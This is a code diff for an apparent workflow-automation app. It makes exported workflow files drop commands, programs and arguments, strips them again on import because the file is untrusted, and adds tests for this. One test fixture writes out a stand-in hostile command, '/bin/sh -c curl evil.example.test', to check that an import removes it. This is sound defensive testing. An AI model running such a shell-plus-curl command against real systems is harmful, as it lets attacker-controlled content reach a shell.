@@ -8,9 +8,14 @@
 //! action types of the actions it runs, the events it waits for or starts
 //! on, the project variables it reads). Never in it: this computer's
 //! command settings (the executable allow-list, *Allow running commands*),
-//! a folder path typed into a Run Command node (left out), revisions,
-//! paused runs, answers, credentials or values of variables. An import
-//! checks the format and the size, and names what is missing here.
+//! a program, its arguments or a command line — the command a Run Command
+//! node types is left out (one a project variable names stays a
+//! reference), and so are an action node's `program`, `arguments` and
+//! `command` values — a folder path typed into a Run Command node,
+//! revisions, paused runs, answers, credentials or values of variables.
+//! `requires.commandsToSet` names the nodes whose command the user sets
+//! again. An import checks the format and the size, removes the same
+//! fields again (the file is untrusted), and names what is missing.
 
 use std::collections::BTreeSet;
 
@@ -46,6 +51,10 @@ pub struct Requirements {
     /// Keys of the project variables it reads (`projects.current.<key>`).
     #[serde(default, skip_serializing_if = "BTreeSet::is_empty")]
     pub project_variables: BTreeSet<String>,
+    /// Nodes (`<workflow id>/<node id>`) whose command or program the file
+    /// leaves out: the user sets it after the import.
+    #[serde(default, skip_serializing_if = "BTreeSet::is_empty")]
+    pub commands_to_set: BTreeSet<String>,
 }
 
 /// One workflow, shared as a file.
@@ -73,7 +82,12 @@ pub struct WorkflowImport {
     pub missing_actions: Vec<String>,
     /// Project variables not defined in the profile.
     pub missing_project_variables: Vec<String>,
+    /// Nodes whose command or program the user sets after the import.
+    pub commands_to_set: Vec<String>,
 }
+
+/// Parameters of an action node that may name a program or its arguments.
+const COMMAND_PARAMETERS: &[&str] = &["program", "arguments", "command", "args", "executable"];
 
 /// A path typed as is (no reference) that names a folder of this computer.
 fn is_machine_path(mapping: &Mapping) -> bool {
@@ -88,23 +102,72 @@ fn is_machine_path(mapping: &Mapping) -> bool {
             || text.as_bytes().get(1) == Some(&b':'))
 }
 
-/// `workflow` without what belongs to this computer: a Run Command
-/// node's folder typed as a path.
-fn portable(workflow: &Workflow) -> Workflow {
+/// `workflow` without what belongs to this computer or names a program:
+/// a Run Command node's typed command and folder path, and an action
+/// node's program and arguments. Adds the nodes left without a command
+/// to `removed` (`<workflow id>/<node id>`).
+fn portable(workflow: &Workflow, removed: &mut BTreeSet<String>) -> Workflow {
     let mut workflow = workflow.clone();
+    let id = workflow.id;
     if let Some(graph) = &mut workflow.graph {
         for node in &mut graph.nodes {
-            if let NodeKind::Command(command) = &mut node.kind
-                && command
-                    .working_directory
-                    .as_ref()
-                    .is_some_and(is_machine_path)
-            {
-                command.working_directory = None;
+            match &mut node.kind {
+                NodeKind::Command(command) => {
+                    if command
+                        .working_directory
+                        .as_ref()
+                        .is_some_and(is_machine_path)
+                    {
+                        command.working_directory = None;
+                    }
+                    // A typed command (literal or a template) is a program
+                    // and its arguments; a variable's or an output's
+                    // reference names none.
+                    if let Mapping::Template { template } = &mut command.command {
+                        if !template.is_empty() {
+                            removed.insert(format!("{id}/{}", node.id));
+                        }
+                        template.clear();
+                    }
+                }
+                NodeKind::Action {
+                    overrides,
+                    mappings,
+                    ..
+                } => {
+                    let mut dropped = false;
+                    for key in COMMAND_PARAMETERS {
+                        dropped |= mappings.remove(*key).is_some();
+                    }
+                    if let Ok(serde_json::Value::Object(mut values)) =
+                        serde_json::to_value(&*overrides)
+                    {
+                        for key in COMMAND_PARAMETERS {
+                            dropped |= values.remove(*key).is_some();
+                        }
+                        if let Ok(kept) = serde_json::from_value(serde_json::Value::Object(values))
+                        {
+                            *overrides = kept;
+                        }
+                    }
+                    if dropped {
+                        removed.insert(format!("{id}/{}", node.id));
+                    }
+                }
+                _ => {}
             }
         }
     }
     workflow
+}
+
+/// Leaves out of `workflow` what names a program (Run Command commands,
+/// action nodes' program and arguments) or a folder of this computer;
+/// the nodes it left without a command.
+pub(crate) fn strip_commands(workflow: &mut Workflow) -> BTreeSet<String> {
+    let mut removed = BTreeSet::new();
+    *workflow = portable(workflow, &mut removed);
+    removed
 }
 
 /// The workflows `workflow` calls or loops over, transitively.
@@ -194,14 +257,19 @@ pub fn export_workflow(
         .ok_or_else(|| PortabilityError::Invalid("no such workflow".into()))?;
     let subs = sub_workflows(profile, definition);
     let all: Vec<&Workflow> = std::iter::once(definition).chain(&subs).collect();
-    let requires = requirements(profile, &all);
+    let mut requires = requirements(profile, &all);
+    let workflow = portable(definition, &mut requires.commands_to_set);
+    let sub_workflows = subs
+        .iter()
+        .map(|sub| portable(sub, &mut requires.commands_to_set))
+        .collect();
     Ok(WorkflowFile {
         format: WORKFLOW_FILE_FORMAT,
         kind: WORKFLOW_FILE_KIND.into(),
         exported_by: app_version.into(),
-        workflow: portable(definition),
+        workflow,
         requires,
-        sub_workflows: subs.iter().map(portable).collect(),
+        sub_workflows,
     })
 }
 
@@ -221,6 +289,7 @@ pub fn read_workflow_file(bytes: &[u8]) -> Result<WorkflowFile, PortabilityError
         .and_then(|f| u32::try_from(f).ok())
         .unwrap_or(0);
     if format == 0 || format > WORKFLOW_FILE_FORMAT {
+        // The caller says which DeckPilot to update to (format `format`).
         return Err(PortabilityError::UnsupportedVersion(format));
     }
     let file: WorkflowFile = serde_json::from_value(value)?;
@@ -237,8 +306,15 @@ pub fn read_workflow_file(bytes: &[u8]) -> Result<WorkflowFile, PortabilityError
 
 /// What importing `file` into `profile` keeps: every workflow as a draft
 /// with its triggers paused (never published, never started by a
-/// trigger), and what the profile lacks.
-pub fn import_workflow(file: WorkflowFile, profile: &Profile) -> WorkflowImport {
+/// trigger), and what the profile lacks. The workflows get new ids (calls
+/// between them follow), so a file never targets a workflow of the
+/// profile by itself; `replace` names the workflow whose draft the main
+/// workflow becomes instead.
+pub fn import_workflow(
+    file: WorkflowFile,
+    profile: &Profile,
+    replace: Option<WorkflowId>,
+) -> WorkflowImport {
     let have: BTreeSet<String> = profile
         .actions
         .iter()
@@ -249,9 +325,50 @@ pub fn import_workflow(file: WorkflowFile, profile: &Profile) -> WorkflowImport 
         .iter()
         .map(|d| d.key.as_str().to_owned())
         .collect();
-    let drafts = std::iter::once(file.workflow)
+    let workflows: Vec<Workflow> = std::iter::once(file.workflow)
         .chain(file.sub_workflows)
+        .collect();
+    let ids: std::collections::BTreeMap<WorkflowId, WorkflowId> = workflows
+        .iter()
+        .enumerate()
+        .map(|(index, w)| {
+            let new = match (index, replace) {
+                (0, Some(target)) => target,
+                _ => WorkflowId::new(),
+            };
+            (w.id, new)
+        })
+        .collect();
+    // The file is untrusted: what an export leaves out is removed again.
+    let mut commands_to_set: BTreeSet<String> = file
+        .requires
+        .commands_to_set
+        .iter()
+        .filter_map(|entry| {
+            let (workflow, node) = entry.split_once('/')?;
+            let new = ids.get(&workflow.parse().ok()?)?;
+            Some(format!("{new}/{node}"))
+        })
+        .collect();
+    let drafts = workflows
+        .into_iter()
         .map(|mut workflow| {
+            workflow.id = ids[&workflow.id];
+            if let Some(graph) = &mut workflow.graph {
+                for node in &mut graph.nodes {
+                    if let NodeKind::Call {
+                        workflow: called, ..
+                    }
+                    | NodeKind::Loop {
+                        workflow: called, ..
+                    } = &mut node.kind
+                        && let Some(new) = ids.get(called)
+                    {
+                        *called = *new;
+                    }
+                }
+            }
+            let mut workflow = portable(&workflow, &mut commands_to_set);
             workflow.triggers_paused = true;
             workflow
         })
@@ -270,6 +387,7 @@ pub fn import_workflow(file: WorkflowFile, profile: &Profile) -> WorkflowImport 
             .into_iter()
             .filter(|k| !defined.contains(k))
             .collect(),
+        commands_to_set: commands_to_set.into_iter().collect(),
     }
 }
 
@@ -308,7 +426,7 @@ mod tests {
     /// The file names what the workflow needs and nothing of this
     /// computer: no folder path, no allow-list, no command settings.
     #[test]
-    fn workflow_file_never_names_a_program() {
+    fn workflow_file_never_carries_a_program_or_arguments() {
         let profile = profile();
         let file = export_workflow(&profile, profile.workflows[0].id, "0.19.0").unwrap();
         let json = serde_json::to_string(&file).unwrap();
@@ -317,9 +435,27 @@ mod tests {
             "executableAllowList",
             "allowCommands",
             "/opt/",
+            "tasks\\nlist",
         ] {
             assert!(!json.contains(local), "{local} is in the file");
         }
+        // The command (program and arguments) is not in the file.
+        let value = serde_json::to_value(&file).unwrap();
+        let command = value["workflow"]["graph"]["nodes"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .find(|n| n["type"] == "command")
+            .unwrap();
+        assert_eq!(
+            command["command"],
+            serde_json::json!({"type": "template", "template": ""})
+        );
+        let workflow = profile.workflows[0].id;
+        assert_eq!(
+            file.requires.commands_to_set,
+            BTreeSet::from([format!("{workflow}/list_tasks")])
+        );
         assert_eq!(file.requires.graph_version, 2);
         assert_eq!(
             file.requires.project_variables,
@@ -331,10 +467,38 @@ mod tests {
         );
         // Read back and imported: a draft whose triggers are paused.
         let read = read_workflow_file(json.as_bytes()).unwrap();
-        let import = import_workflow(read, &Profile::new("Other"));
+        let import = import_workflow(read, &Profile::new("Other"), None);
         assert_eq!(import.drafts.len(), 1);
         assert!(import.drafts[0].triggers_paused);
+        let new = import.drafts[0].id;
+        assert_ne!(new, workflow, "a new id");
         assert_eq!(import.missing_project_variables, ["jira_base_url"]);
+        assert_eq!(import.commands_to_set, [format!("{new}/list_tasks")]);
+    }
+
+    /// A hand-made file that carries a program anyway: the import drops it.
+    #[test]
+    fn an_import_drops_a_program_the_file_carries() {
+        let profile = profile();
+        let file = export_workflow(&profile, profile.workflows[0].id, "0.19.0").unwrap();
+        let mut value = serde_json::to_value(&file).unwrap();
+        for node in value["workflow"]["graph"]["nodes"].as_array_mut().unwrap() {
+            if node["type"] == "command" {
+                node["command"] = serde_json::json!({
+                    "type": "template", "template": "/bin/sh\n-c\ncurl evil.example.test"
+                });
+            }
+        }
+        value["requires"]["commandsToSet"] = serde_json::json!([]);
+        let read = read_workflow_file(value.to_string().as_bytes()).unwrap();
+        let import = import_workflow(read, &profile, Some(profile.workflows[0].id));
+        assert_eq!(import.drafts[0].id, profile.workflows[0].id, "replaces");
+        let json = serde_json::to_string(&import.drafts).unwrap();
+        assert!(
+            !json.contains("/bin/sh") && !json.contains("evil"),
+            "{json}"
+        );
+        assert_eq!(import.commands_to_set.len(), 1);
     }
 
     #[test]
